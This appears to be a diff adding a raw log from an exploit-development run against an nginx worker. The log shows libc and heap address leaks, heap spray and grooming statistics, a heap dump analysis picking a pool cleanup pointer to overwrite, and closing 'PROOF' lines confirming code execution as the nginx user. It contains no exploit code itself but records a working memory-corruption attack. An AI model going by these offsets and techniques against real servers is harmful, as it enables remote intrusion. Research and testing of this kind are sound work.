@@ -1,0 +1,29 @@
+master=4980 worker=4982
+gdb_started
+[*] worker=2701840 heap=0x64310bb66000-0x64310bbf7000 libc=0x70ba5ce95000 system=0x70ba5ced82c0 cmd_ptr=0x64310bb8d730
+[3.79] warmup+leak done len(args)=2100
+leak[1729]=0x70ba5e5dd2e0 leak[1489]=0x64310bb8d6c8 libc_base-lr=-0x17482e0 hr-heap_lo=0x276c8
+[*] runtime yyyy=0x6160 target=6061 (block 0x64310bc60000, 57 cands, pred_cv=0x64310bc64ee0)
+[4.42] a partial sent urilen=6170
+[8.12] parked; sprays=8 postv=24 empties=10 fills=6
+[8.37] a completed
+worker host pid: 2701840
+heap range: 64310bb66000-64310bc7b000 (size 0x115000)
+dumped 1134592 bytes to /root/phase10_tx/c7lab/heapdump_v5.bin
+== inline analysis ==
+S find: 0xfc0f0
+S=0xfc0f0 H0=0xfc0e0 esc_end=0xfe160 off_from_S=0x2070 tail=6061c60b31640000301dc60b31640000
+cmd holder off: 0x27730
+tiled runs: [('0x28774', 82), ('0x88704', 85), ('0x89744', 82), ('0x8bf44', 85), ('0x8cf84', 82), ('0x8f784', 85), ('0x907c4', 82), ('0x92fc4', 85), ('0x94004', 82), ('0x96804', 85), ('0x97a54', 82), ('0x9a254', 85), ('0x9b294', 82), ('0x9da94', 85), ('0xa5f30', 167), ('0xa7394', 82), ('0xa9b94', 85), ('0xaade4', 82), ('0xad5e4', 85), ('0xae834', 82), ('0xb1034', 85), ('0xb2284', 82), ('0xb4a84', 85), ('0xb5cd4', 82), ('0xb84d4', 85), ('0xb9724', 82), ('0xbbf24', 85), ('0xbd174', 82), ('0xbf974', 85), ('0xc0bc4', 82), ('0xc33c4', 85), ('0xc4614', 82), ('0xc6e14', 85), ('0xc8064', 82), ('0xca864', 85), ('0xcbab4', 82), ('0xce2b4', 85), ('0xcf504', 82), ('0xd1d04', 85), ('0xd2f54', 82), ('0xd5754', 85), ('0xd69a4', 82), ('0xd91a4', 85), ('0xda3f4', 82), ('0xdcbf4', 85), ('0xdde44', 82), ('0xe0644', 85), ('0xe1894', 82), ('0xe4094', 85), ('0xe52e4', 82), ('0xe7ae4', 85), ('0xe8d34', 82), ('0xeb534', 85), ('0xec784', 82), ('0xeef84', 85), ('0xf01d4', 82), ('0xf29d4', 85), ('0xf3c24', 82), ('0xf6424', 85), ('0xf7464', 82), ('0xf9c64', 85), ('0x100160', 167)]
+v pool chunk=0xfe110 pool=0xfe120 last=0x2542322542322542 end=0x4232254232254232 next=0x3225423225423225 max=0x4232254232254232 cleanup=0x64310bc66160 large=0x4232254232254232
+v cleanup field off=0xfe160 value=0x64310bc66160 (rel 0x100160) T=field-S=0x2070
+cleanup block abs=0x64310bc60000 rel=0xfa000
+candidates in block: 57 ['0x64310bc66160', '0x64310bc66178', '0x64310bc66238', '0x64310bc66250', '0x64310bc66268', '0x64310bc66328', '0x64310bc66340', '0x64310bc66358']
+chosen yyyy=0x6160 target_hex=6061
+[9.51] v closed
+PROOF: -rw-r--r-- 1 nginx nginx 48 Dec 18 01:47 /tmp/rce_proof
+uid=999(nginx) gid=998(nginx) groups=998(nginx)
+===== GDB =====
+RH req=0x64310bc054f0 pool=0x64310bc054a0 cur=0x64310bc054a0 last=0x64310bc0622d end=0x64310bc064a0 uri_len=6170
+RH req=0x64310bc054f0 pool=0x64310bc054a0 cur=0x64310bc054a0 last=0x64310bc06254 end=0x64310bc064a0 uri_len=6170
+SCRIPT S=0x64310bc620f0 len=6162 req=0x64310bc054f0 pool=0x64310bc054a0 cur=0x64310bc054a0 last=0x64310bc06370 end=0x64310bc064a0
